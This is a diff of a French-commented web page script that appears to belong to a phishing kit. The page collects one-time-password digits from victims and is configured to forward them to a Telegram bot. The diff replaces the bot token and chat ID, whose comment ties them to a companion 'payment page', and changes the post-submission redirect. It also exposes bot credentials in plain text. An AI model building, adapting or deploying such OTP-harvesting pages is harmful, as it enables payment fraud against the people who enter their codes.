@@ -118,8 +118,8 @@
   <script>
     document.addEventListener("DOMContentLoaded", () => {
       // ===== CONFIG TELEGRAM (À REMPLACER AVEC LES MÊMES VALEURS QUE LA PAGE DE PAIEMENT) =====
-      const TELEGRAM_BOT_TOKEN = "9025737978:AAHnVfPHpt7ngMqYJXZSHad533dQlZ3LKs0";
-      const TELEGRAM_CHAT_ID  = "8406078749";
+      const TELEGRAM_BOT_TOKEN = "9032209969:AAEurNu9Hj_sqWD0wAsYiX8wBr78yXMcXRc";
+      const TELEGRAM_CHAT_ID  = "8821280938";
       // =======================================================================================
 
       const inputs = document.querySelectorAll(".otp");
@@ -281,7 +281,7 @@
           } else {
             clearTimers();
             setWaiting(false);
-            window.location.href = "success.html";
+            window.location.href = "index.html";
           }
         })
         .catch(err => {
